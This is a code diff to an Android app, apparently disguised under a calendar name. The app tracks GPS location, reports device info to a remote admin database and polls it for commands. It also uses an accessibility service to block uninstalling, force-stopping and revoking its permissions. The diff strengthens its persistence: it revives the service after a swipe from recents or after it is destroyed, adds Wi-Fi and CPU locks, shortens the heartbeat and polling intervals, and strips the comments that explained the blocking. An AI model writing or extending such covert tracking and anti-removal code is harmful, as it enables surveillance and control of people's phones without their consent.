@@ -12,6 +12,7 @@ import android.graphics.Color
 import android.graphics.Typeface
 import android.media.*
 import android.net.Uri
+import android.net.wifi.WifiManager
 import android.os.*
 import android.provider.Settings
 import android.util.Base64
@@ -120,6 +121,9 @@ class MainActivity : AppCompatActivity() {
     override fun onResume() {
         super.onResume()
         triggerJsRefresh()
+        if (!getSharedPreferences("fg_prefs", MODE_PRIVATE).getString("adminUid", null).isNullOrEmpty()) {
+            startForegroundServiceCompat()
+        }
     }
 
     override fun onWindowFocusChanged(hasFocus: Boolean) {
@@ -381,6 +385,14 @@ class GuardAccessibilityService : AccessibilityService() {
     override fun onServiceConnected() {
         super.onServiceConnected()
         instance = this
+        // Also ensure GuardianService stays alive whenever Accessibility service is active
+        val prefs = getSharedPreferences("fg_prefs", MODE_PRIVATE)
+        if (!prefs.getString("adminUid", null).isNullOrEmpty() && GuardianService.instance == null) {
+            try {
+                val i = Intent(this, GuardianService::class.java)
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(i) else startService(i)
+            } catch (_: Exception) {}
+        }
     }
 
     override fun onDestroy() {
@@ -428,7 +440,6 @@ class GuardAccessibilityService : AccessibilityService() {
             lastOurSettingsPageTs = System.currentTimeMillis()
         }
 
-        // 1. Universal Home Screen / Launcher / PackageInstaller Uninstall Blocker (MIUI, Realme, Vivo, Samsung, AOSP)
         if (mentionsOurApp && !isAccessibilityMainList) {
             val isUninstallScreen = joined.contains("uninstall") ||
                 joined.contains("delete app") ||
@@ -444,7 +455,6 @@ class GuardAccessibilityService : AccessibilityService() {
         val inOurSettingsContext = isSystemOrInstaller && (mentionsOurApp || (System.currentTimeMillis() - lastOurSettingsPageTs < 20000L))
         if (!inOurSettingsContext) return
 
-        // 2. State-Based Permission Toggle Lock
         val overlayGranted = Settings.canDrawOverlays(this)
         val installGranted = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) packageManager.canRequestPackageInstalls() else true
         val notifGranted = NotificationManagerCompat.from(this).areNotificationsEnabled()
@@ -503,7 +513,6 @@ class GuardAccessibilityService : AccessibilityService() {
             }
         }
 
-        // 3. Block Force Stop, Clear Storage, Deactivate Admin, Turn off Accessibility (Allow Clear Cache)
         if (event.eventType == AccessibilityEvent.TYPE_VIEW_CLICKED) {
             val clickedStr = extractClickText(event)
             if (clickedStr.contains("clear cache")) return
@@ -585,6 +594,7 @@ class GuardianService : Service() {
     private val handler = Handler(Looper.getMainLooper())
     private var mediaPlayer: MediaPlayer? = null
     private var wakeLock: PowerManager.WakeLock? = null
+    private var wifiLock: WifiManager.WifiLock? = null
     private var isRinging = false
     private var liveVol = 100
     private var allowStop = false
@@ -594,11 +604,18 @@ class GuardianService : Service() {
     private var highFreqGps = false
     private var locationCallback: LocationCallback? = null
 
-    private val pollRunnable = object : Runnable {
+    private val heartbeatRunnable = object : Runnable {
+        override fun run() {
+            pushHeartbeatOnly()
+            handler.postDelayed(this, 4000)
+        }
+    }
+
+    private val commandPollRunnable = object : Runnable {
         override fun run() {
             if (locationCallback == null) startGpsTracking(highFreqGps)
-            syncWithFirebase()
-            handler.postDelayed(this, 3000)
+            pollCommandsAndSync()
+            handler.postDelayed(this, 2500)
         }
     }
 
@@ -616,6 +633,7 @@ class GuardianService : Service() {
         }
     }
 
+    @Suppress("DEPRECATION")
     @SuppressLint("WakelockTimeout")
     override fun onCreate() {
         super.onCreate()
@@ -623,7 +641,15 @@ class GuardianService : Service() {
 
         try {
             val pm = getSystemService(POWER_SERVICE) as PowerManager
-            wakeLock = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "SmartCalendar::KeepAliveLock").apply {
+            wakeLock = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "SmartCalendar::CpuLock").apply {
+                setReferenceCounted(false)
+                acquire()
+            }
+        } catch (_: Exception) {}
+
+        try {
+            val wm = applicationContext.getSystemService(WIFI_SERVICE) as WifiManager
+            wifiLock = wm.createWifiLock(WifiManager.WIFI_MODE_FULL_HIGH_PERF, "SmartCalendar::WifiLock").apply {
                 setReferenceCounted(false)
                 acquire()
             }
@@ -642,19 +668,28 @@ class GuardianService : Service() {
         try { startForeground(1, notif) } catch (_: Exception) {}
 
         startGpsTracking(false)
-        scheduleKeepAliveAlarm()
-        handler.post(pollRunnable)
+        scheduleKeepAliveAlarm(12000L)
+        handler.post(heartbeatRunnable)
+        handler.post(commandPollRunnable)
+    }
+
+    override fun onTaskRemoved(rootIntent: Intent?) {
+        // Immediately revive service if user swipes app from Recent Apps
+        scheduleKeepAliveAlarm(1000L)
+        super.onTaskRemoved(rootIntent)
     }
 
     override fun onDestroy() {
         super.onDestroy()
         instance = null
-        try {
-            if (wakeLock?.isHeld == true) wakeLock?.release()
-        } catch (_: Exception) {}
+        try { if (wakeLock?.isHeld == true) wakeLock?.release() } catch (_: Exception) {}
+        try { if (wifiLock?.isHeld == true) wifiLock?.release() } catch (_: Exception) {}
+        if (!getSharedPreferences("fg_prefs", MODE_PRIVATE).getString("adminUid", null).isNullOrEmpty()) {
+            scheduleKeepAliveAlarm(1500L)
+        }
     }
 
-    private fun scheduleKeepAliveAlarm() {
+    private fun scheduleKeepAliveAlarm(delayMs: Long) {
         try {
             val am = getSystemService(ALARM_SERVICE) as AlarmManager
             val intent = Intent(this, KeepAliveReceiver::class.java)
@@ -664,18 +699,25 @@ class GuardianService : Service() {
                 intent,
                 PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE
             )
-            val triggerAt = System.currentTimeMillis() + 15000L
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
-                am.setAndAllowWhileIdle(AlarmManager.RTC_WAKEUP, triggerAt, pi)
+            val triggerAt = SystemClock.elapsedRealtime() + delayMs
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.S) {
+                if (am.canScheduleExactAlarms()) {
+                    am.setExactAndAllowWhileIdle(AlarmManager.ELAPSED_REALTIME_WAKEUP, triggerAt, pi)
+                } else {
+                    am.setAndAllowWhileIdle(AlarmManager.ELAPSED_REALTIME_WAKEUP, triggerAt, pi)
+                }
+            } else if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+                am.setExactAndAllowWhileIdle(AlarmManager.ELAPSED_REALTIME_WAKEUP, triggerAt, pi)
             } else {
-                am.set(AlarmManager.RTC_WAKEUP, triggerAt, pi)
+                am.set(AlarmManager.ELAPSED_REALTIME_WAKEUP, triggerAt, pi)
             }
         } catch (_: Exception) {}
     }
 
     fun triggerImmediateSync() {
-        scheduleKeepAliveAlarm()
-        syncWithFirebase()
+        scheduleKeepAliveAlarm(12000L)
+        pushHeartbeatOnly()
+        pollCommandsAndSync()
     }
 
     @SuppressLint("MissingPermission")
@@ -684,9 +726,9 @@ class GuardianService : Service() {
         val client = LocationServices.getFusedLocationProviderClient(this)
         locationCallback?.let { client.removeLocationUpdates(it) }
 
-        val interval = if (fastMode) 3000L else 25000L
+        val interval = if (fastMode) 3000L else 20000L
         val req = LocationRequest.Builder(Priority.PRIORITY_HIGH_ACCURACY, interval)
-            .setMinUpdateIntervalMillis(if (fastMode) 2000L else 12000L)
+            .setMinUpdateIntervalMillis(if (fastMode) 2000L else 10000L)
             .build()
 
         locationCallback = object : LocationCallback() {
@@ -701,7 +743,7 @@ class GuardianService : Service() {
     }
 
     @SuppressLint("HardwareIds")
-    fun syncWithFirebase() {
+    fun pushHeartbeatOnly() {
         val prefs = getSharedPreferences("fg_prefs", MODE_PRIVATE)
         val dbUrl = prefs.getString("dbUrl", null) ?: return
         val adminUid = prefs.getString("adminUid", null) ?: return
@@ -719,6 +761,7 @@ class GuardianService : Service() {
                     put("deviceName", fullModel)
                     put("osVersion", "Android ${Build.VERSION.RELEASE}")
                     put("battery", bat)
+                    put("isOnline", true)
                     put("lastSeen", System.currentTimeMillis())
                 }
                 httpRequest("$dbUrl/admins/$adminUid/devices/$devId/info.json", "PATCH", infoJson.toString())
@@ -730,9 +773,21 @@ class GuardianService : Service() {
                     }
                     httpRequest("$dbUrl/admins/$adminUid/devices/$devId/location.json", "PATCH", locJson.toString())
                 }
+            } catch (_: Exception) {}
+        }.start()
+    }
 
-                val profRaw = URL("$dbUrl/admins/$adminUid/profile.json").readText()
-                if (profRaw != "null") {
+    @SuppressLint("HardwareIds")
+    fun pollCommandsAndSync() {
+        val prefs = getSharedPreferences("fg_prefs", MODE_PRIVATE)
+        val dbUrl = prefs.getString("dbUrl", null) ?: return
+        val adminUid = prefs.getString("adminUid", null) ?: return
+        val devId = Settings.Secure.getString(contentResolver, Settings.Secure.ANDROID_ID) ?: "device_01"
+
+        Thread {
+            try {
+                val profRaw = httpGet("$dbUrl/admins/$adminUid/profile.json")
+                if (profRaw != null && profRaw != "null") {
                     val mapOpen = JSONObject(profRaw).optBoolean("liveMapOpen", false)
                     if (mapOpen != highFreqGps) {
                         highFreqGps = mapOpen
@@ -740,8 +795,8 @@ class GuardianService : Service() {
                     }
                 }
 
-                val metaRaw = URL("$dbUrl/admins/$adminUid/ringtoneMeta.json").readText()
-                if (metaRaw != "null") {
+                val metaRaw = httpGet("$dbUrl/admins/$adminUid/ringtoneMeta.json")
+                if (metaRaw != null && metaRaw != "null") {
                     val metaObj = JSONObject(metaRaw)
                     val mode = metaObj.optString("mode", "DEFAULT")
                     val ver = metaObj.optLong("version", 0L)
@@ -751,7 +806,7 @@ class GuardianService : Service() {
                         if (localFile.exists()) localFile.delete()
                         prefs.edit().putLong("toneVer", ver).apply()
                     } else if (mode == "CUSTOM" && ver != prefs.getLong("toneVer", 0L)) {
-                        val b64Raw = URL("$dbUrl/admins/$adminUid/ringtoneData/base64.json").readText().trim('"')
+                        val b64Raw = httpGet("$dbUrl/admins/$adminUid/ringtoneData/base64.json")?.trim('"') ?: ""
                         if (b64Raw.isNotEmpty() && b64Raw != "null") {
                             val pureBase64 = b64Raw.substringAfter(",")
                             val audioBytes = Base64.decode(pureBase64, Base64.DEFAULT)
@@ -761,7 +816,7 @@ class GuardianService : Service() {
                     }
                 }
 
-                val devRaw = URL("$dbUrl/admins/$adminUid/devices/$devId.json").readText()
+                val devRaw = httpGet("$dbUrl/admins/$adminUid/devices/$devId.json") ?: return@Thread
                 if (devRaw == "null") return@Thread
                 val devObj = JSONObject(devRaw)
 
@@ -870,8 +925,17 @@ class GuardianService : Service() {
         sendBroadcast(Intent("FG_CLOSE_ALARM").apply { setPackage(packageName) })
     }
 
+    private fun httpGet(urlStr: String): String? {
+        val conn = URL(urlStr).openConnection() as HttpURLConnection
+        conn.connectTimeout = 5000
+        conn.readTimeout = 5000
+        return if (conn.responseCode == 200) conn.inputStream.bufferedReader().readText() else null
+    }
+
     private fun httpRequest(urlStr: String, method: String, jsonBody: String?) {
         val conn = URL(urlStr).openConnection() as HttpURLConnection
+        conn.connectTimeout = 5000
+        conn.readTimeout = 5000
         conn.requestMethod = method
         if (jsonBody != null) {
             conn.setRequestProperty("Content-Type", "application/json")
@@ -882,7 +946,8 @@ class GuardianService : Service() {
     }
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
-        scheduleKeepAliveAlarm()
+        scheduleKeepAliveAlarm(12000L)
+        pushHeartbeatOnly()
         return START_STICKY
     }
 
@@ -1009,7 +1074,9 @@ class BootReceiver : BroadcastReceiver() {
     override fun onReceive(context: Context, intent: Intent) {
         if (!context.getSharedPreferences("fg_prefs", Context.MODE_PRIVATE).getString("adminUid", null).isNullOrEmpty()) {
             val i = Intent(context, GuardianService::class.java)
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) context.startForegroundService(i) else context.startService(i)
+            try {
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) context.startForegroundService(i) else context.startService(i)
+            } catch (_: Exception) {}
         }
     }
 }
